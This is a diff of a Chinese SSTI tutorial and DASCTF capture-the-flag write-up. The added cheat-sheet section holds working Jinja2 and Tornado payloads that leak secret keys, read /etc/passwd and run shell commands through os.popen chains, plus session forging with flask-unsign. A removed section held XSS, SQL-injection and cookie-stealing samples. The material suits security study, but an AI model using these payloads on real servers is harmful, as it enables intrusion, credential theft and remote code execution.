@@ -8,11 +8,11 @@
 
 1. [什么是 SSTI](#一什么是-ssti)
 2. [SSTI 的成因（为什么会有这个漏洞）](#二ssti-的成因为什么会有这个漏洞)
-3. [SSTI 与其他 Web 漏洞的区别](#三ssti-与其他-web-漏洞的区别)
-4. [SSTI 的完整利用流程](#四ssti-的完整利用流程)
-5. [实战：DASCTF 题目完整解析](#五实战dasctf-题目完整解析)
-6. [Tornado 模板引擎的 SSTI 利用](#六tornado-模板引擎的-ssti-利用)
-7. [SSTI 进阶：获取敏感信息 / 读文件 / RCE](#七ssti-进阶获取敏感信息--读文件--rce)
+3. [SSTI 的完整利用流程](#三ssti-的完整利用流程)
+4. [实战：DASCTF 题目完整解析](#四实战dasctf-题目完整解析)
+5. [Tornado 模板引擎的 SSTI 利用](#五tornado-模板引擎的-ssti-利用)
+6. [SSTI 进阶：获取敏感信息 / 读文件 / RCE](#六ssti-进阶获取敏感信息--读文件--rce)
+7. [SSTI 利用方法速查（payload 大全）](#七ssti-利用方法速查payload-大全)
 8. [SSTI 的绕过技巧](#八ssti-的绕过技巧)
 9. [SSTI 的防御与修复](#九ssti-的防御与修复)
 10. [总结](#十总结)
@@ -84,50 +84,7 @@ def error():
 
 ---
 
-## 三、SSTI 与其他 Web 漏洞的区别
-
-### 3.1 核心速查表
-
-| 漏洞 | 根因 | 注入的对象 | 影响 | 典型例子 |
-|------|------|-----------|------|---------|
-| **SSTI** | 用户输入拼进**模板引擎** | 模板语法/代码 | 执行服务端代码、读文件、RCE | `{{7*7}}` → 49 |
-| **SQL 注入** | 用户输入拼进 **SQL 语句** | SQL 片段 | 读写数据库、登录绕过 | `' OR 1=1 --` |
-| **XSS** | 用户输入拼进 **HTML/JS 页面**（浏览器执行） | HTML/JS 脚本 | 窃取 Cookie、会话劫持 | `<script>alert(1)</script>` |
-| **命令注入** | 用户输入拼进 **系统命令** | shell 命令 | 服务器命令执行 | `; cat /etc/passwd` |
-| **文件包含** | 用户输入**指定要加载的文件路径** | 文件路径 | 读文件、配合日志拿 shell | `?file=../../etc/passwd` |
-| **SSRF** | 服务器根据用户输入**去请求另一个地址** | URL/地址 | 探测内网、访问内部服务 | `?url=http://127.0.0.1` |
-| **文件上传** | 上传文件**未校验类型/内容** | 恶意文件 | 上传 webshell | 上传 `.php` 木马 |
-
-### 3.2 最容易混淆的三者
-
-**SQL 注入 vs SSTI vs XSS —— 都是「注入」，区别在「在哪执行」：**
-- **SQL 注入**：注入进 SQL 语句，在**数据库**执行 → 拿数据。
-- **SSTI**：注入进模板引擎语法，在**服务器渲染时**执行 → 执行服务器代码/命令。
-- **XSS**：注入进页面 HTML/JS，在**受害者浏览器**执行 → 攻击的是**客户端**。
-
-> **记忆口诀：XSS 打浏览器（前端），SQL/SSTI 打服务器（后端）。**
-
-**直观区分：**
-- 传 `<script>alert(1)</script>` 弹窗 → 多半 **XSS**
-- 传 `{{7*7}}` 变 `49` → 多半 **SSTI**
-- 传 `' or 1=1` 登录绕过 → 多半 **SQL 注入**
-
-### 3.3 SSTI vs 命令注入
-
-两者都能执行服务器命令，但入口不同：
-- **命令注入**：参数直接拼进 `system()`/`exec()`，如 `ping 127.0.0.1; whoami`。
-- **SSTI**：参数被模板引擎当模板语法解析，需先绕过模板限制、找到能调用系统命令的对象（如 `.os.popen()`）。
-
-### 3.4 SSTI vs XSS（特别重要：关于拿 Cookie）
-
-> **偷浏览器的 Cookie → 是 XSS 的活；拿服务端 session/密钥去伪造身份 → 是 SSTI 更擅长的。**
-
-- **XSS**：在受害者浏览器执行 JS，用 `fetch('/steal?c='+document.cookie)` 把别人的 Cookie 发给攻击者。
-- **SSTI**：在服务器端执行，拿到服务端数据（session/secret/config），用来伪造身份。
-
----
-
-## 四、SSTI 的完整利用流程
+## 三、SSTI 的完整利用流程
 
 ```
 发现入口 → 确认引擎 → 判断可利用 → 升级（读文件 → RCE）
@@ -153,7 +110,56 @@ def error():
 
 **关键判断**：若 `{{7*7}}` 返回 `49`（而非原样打印），说明模板引擎把输入当代码执行 → 存在 SSTI。
 
-### 4.3 第三步：确认引擎并逐步升级
+### 4.3 判断 SSTI 的系统方法论（如何确认是不是 SSTI）
+
+判断 SSTI 的核心：**看服务器是否「执行」了你提交的模板语法，而不是原样显示。**
+
+**① 确认输入被渲染进页面（能否触发点）**
+先确认你的输入会不会被回显/处理：
+```
+?msg=Hello   → 回显 Hello？   → 输入被放进了页面（有利用可能）
+?msg=        → 回显空/默认值？
+```
+普通字符串能回显，说明参数确实被渲染/使用了。
+
+**② 探测模板引擎（最关键）**
+用数学表达式试探，看引擎是否把你的输入当**表达式执行**：
+
+| 输入 | 执行响应 | 引擎 |
+|------|---------|------|
+| `{{7*7}}` | 49 | Jinja2 / Twig / Nunjucks |
+| `${7*7}` | 49 | Freemarker |
+| `<%= 7*7 %>` | 49 | ERB（Ruby） |
+| `#{7*7}` | 49 | Ruby/Slim |
+| `{{7*'7'}}` | `7777777` | Jinja2（字符串重复） |
+
+- ✅ 返回 `49`（而非原样打印）→ 引擎执行了你的代码 → **存在 SSTI**
+- ❌ 原样显示 `{{7*7}}` → 没执行；可能是普通字符串拼接或没用模板引擎
+
+**③ 排除混淆项（避免误判）**
+
+| 现象 | 可能原因 |
+|------|---------|
+| 提交 `{{7*7}}` 变 `ORZ` / 固定提示 | 被**过滤/拦截**，或走了别的条件分支 |
+| 提交 `<script>alert(1)</script>` 弹窗 | 是 **XSS**（浏览器执行），非 SSTI |
+| 普通字符串正常回显，但 `{{` 一加就变 `ORZ` | 花括号被**过滤**，非模板执行 |
+
+> **实战提醒**：`?msg=Hello` 回显 `Hello` 但 `{{7*7}}` 变 `ORZ`，这是一个「假阴性」信号 —— 说明花括号可能被拦截，真正的模板执行点在别处，或需要绕过（参考第八节）。
+
+**④ 验证可利用性**
+若 `{{7*7}}` 返回 `49`，用更有信息量的输入确认：
+```jinja
+{{config}}                # 读配置
+{{handler.settings}}      # Tornado 读取应用配置（本题突破口）
+```
+能读出 `config` / `handler.settings` 等敏感数据 → **确认可利用，且为高危 SSTI**。
+
+**⑤ 判断执行位置（客户端 vs 服务端）**
+- **服务端模板渲染**（Jinja2/Twig/Tornado）→ 能读服务端数据、RCE，典型高危害 SSTI。
+- **客户端模板渲染**（某些 JS 前端模板）→ 偏向 XSS，危害不同。
+- 方法：看能否执行**需要服务器能力**的代码（读服务器文件、执行系统命令成功）→ 说明是服务端 SSTI。
+
+### 4.4 第三步：确认引擎并逐步升级
 
 以 Jinja2 / Flask 为例（最常见）：
 ```jinja
@@ -167,7 +173,7 @@ def error():
 
 ---
 
-## 五、实战：DASCTF 题目完整解析
+## 四、实战：DASCTF 题目完整解析
 
 > 靶场地址：`http://fc6166470db1b8ab80cc678d.http-ctf2.dasctf.com/`
 > 考察技术栈：Tornado 模板 + MD5 签名校验
@@ -299,7 +305,7 @@ CTF2{5a8aa64e-0b84-4e68-897e-9903e591a000}
 
 ---
 
-## 六、Tornado 模板引擎的 SSTI 利用
+## 五、Tornado 模板引擎的 SSTI 利用
 
 Tornado 是 Python 的异步 Web 框架，自带模板引擎（`{{ }}` / `{% %}` 语法），是本题的技术栈。
 
@@ -346,9 +352,9 @@ Tornado 是 Python 的异步 Web 框架，自带模板引擎（`{{ }}` / `{% %}`
 
 ---
 
-## 七、SSTI 进阶：获取敏感信息 / 读文件 / RCE
+## 六、SSTI 进阶：获取敏感信息 / 读文件 / RCE
 
-### 7.1 读取请求 / Cookie（服务端 SSTI）
+### 6.1 读取请求 / Cookie（服务端 SSTI）
 
 ```jinja
 {{ request.cookies }}                     # 服务端收到的 Cookie
@@ -356,7 +362,7 @@ Tornado 是 Python 的异步 Web 框架，自带模板引擎（`{{ }}` / `{% %}`
 {{ url_for.__globals__['request'].cookies }}
 ```
 
-### 7.2 读取服务端 session / secret_key（高价值）
+### 6.2 读取服务端 session / secret_key（高价值）
 
 ```jinja
 {{ config }}                              # 可泄露 SECRET_KEY
@@ -370,7 +376,7 @@ Tornado 是 Python 的异步 Web 框架，自带模板引擎（`{{ }}` / `{% %}`
 flask-unsign --sign --cookie "{'user': 'admin'}" --secret '你的secret_key'
 ```
 
-### 7.3 命令执行（RCE）读文件
+### 6.3 命令执行（RCE）读文件
 
 ```jinja
 {{ cycler.__init__.__globals__.os.popen('env').read() }}              # 环境变量
@@ -380,7 +386,118 @@ flask-unsign --sign --cookie "{'user': 'admin'}" --secret '你的secret_key'
 {{ cycler.__init__.__globals__.os.popen('find / -name "*flag*" 2>/dev/null').read() }}
 ```
 
-### 7.4 自动化工具
+### 6.4 自动化工具
+
+- **Tplmap**：SSTI 自动化检测工具（类似 SQLMap 之于 SQL 注入）。
+  ```bash
+  python tplmap.py -u "http://.../error?msg=INJECT"
+  ```
+  能自动识别引擎、尝试读文件、执行命令。
+
+---
+
+## 七、SSTI 利用方法速查（payload 大全）
+
+> 本节按「目标」分类整理 SSTI 的常用 payload，分引擎标注，方便做题时直接查阅、按需取用。
+
+### 7.0 利用总思路：逐步升级
+
+```
+探测确认 → 信息泄露(读配置/请求) → 读文件 → 伪造身份 → RCE(命令执行) → 提权/读flag
+```
+每一层都建立在上一层之上，拿到更多权限和信息才能进入下一层。
+
+### 7.1 信息泄露（最基础）
+
+读取模板上下文暴露的敏感对象：
+
+```jinja
+{{ config }}                        # 应用配置
+{{ handler.settings }}              # Tornado 配置（可能泄露 cookie_secret）
+{{ request }}                       # 当前请求
+{{ self }}                          # 当前模板对象
+{{ ''.__class__.__mro__ }}          # 类继承链，探测能力边界
+{{ settings }}                      # 框架配置
+```
+**目标**：找密钥（cookie_secret、SECRET_KEY）、找可用对象、判断引擎。
+
+### 7.2 读取请求 / Cookie
+
+```jinja
+{{ request.cookies }}                # 服务端收到的 Cookie
+{{ request.cookies.get('session') }}
+{{ request.headers }}                # 请求头
+{{ url_for.__globals__['request'].cookies }}
+```
+
+### 7.3 读取服务端 session / 密钥（高价值）
+
+```jinja
+{{ config['SECRET_KEY'] }}
+{{ handler.settings['cookie_secret'] }}
+{{ self.__init__.__globals__['os'].environ }}   # 环境变量里的密钥
+```
+拿到密钥后，可用工具离线伪造任意用户身份：
+```bash
+flask-unsign --sign --cookie "{'user': 'admin'}" --secret '你的secret_key'
+```
+
+### 7.4 读文件（信息泄露升级）
+
+**Jinja2：**
+```jinja
+{{ get_flashed_messages.__globals__.__builtins__.open('/etc/passwd').read() }}
+{{ ''.__class__.__mro__[1].__subclasses__()[索引].__init__.__globals__['__builtins__']['open']('/etc/passwd').read() }}
+```
+**Tornado：**
+```jinja
+{{ handler.__init__.__globals__['__builtins__']['open']('/etc/passwd').read() }}
+```
+
+### 7.5 命令执行（RCE，最高危害）
+
+拿到 `__builtins__` 里的 `__import__` 后调用 `os` / `subprocess` 执行系统命令。
+
+**经典链（`__mro__` + `__subclasses__` 枚举）：**
+```jinja
+{{ ''.__class__.__mro__[1].__subclasses__() }}   # 枚举所有子类
+# 找 <class 'warnings.catch_warnings'> 或 <class '..._frozen_importlib.BuiltinImporter'> 的索引
+{{ ''.__class__.__mro__[1].__subclasses__()[索引].__init__.__globals__['__builtins__']['__import__']('os').popen('id').read() }}
+```
+
+**更简洁的可用对象链：**
+```jinja
+{{ cycler.__init__.__globals__.os.popen('id').read() }}                                          # Jinja2
+{{ handler.__init__.__globals__['__builtins__']['__import__']('os').popen('id').read() }}        # Tornado
+{{ config.__class__.__init__.__globals__['os'].popen('ls').read() }}
+```
+
+**常用 RCE 命令：**
+```jinja
+...popen('id').read()                        # 当前用户
+...popen('cat /flag').read()                 # 读 flag（CTF 常见）
+...popen('ls -la /').read()                  # 列目录
+...popen('find / -name "*flag*" 2>/dev/null').read()
+...popen('cat /etc/passwd').read()           # 读系统用户文件
+...popen('env').read()                       # 环境变量
+...popen('cat /app/config.py').read()        # 读源码配置（找密钥/隐藏逻辑）
+```
+
+### 7.6 组合利用（结合其他漏洞）
+
+- **读源码** → 发现更多隐藏接口 / 注入点。
+- **拿密钥伪造 session** → 登录绕过 / 提权。
+- **RCE 种 shell** → 持续控制（写 webshell、反弹 shell）。
+- **读数据库配置** → 配合 SQL 类利用。
+
+### 7.7 利用时的关键技巧
+
+- **`{{7*7}}` 先探测引擎** → 不同引擎 payload 不同。
+- **`__subclasses__` 需要找索引** → 用浏览器/脚本枚举，确定哪个类可访问 `os` / `file`。
+- **Tornado 尽量直接访问 `handler` / `request`**，往往比 `__subclasses__` 枚举更省事。
+- **遇到过滤**（关键词、`__`、空格、花括号被禁），参考下一节「绕过技巧」。
+
+### 7.8 自动化工具
 
 - **Tplmap**：SSTI 自动化检测工具（类似 SQLMap 之于 SQL 注入）。
   ```bash
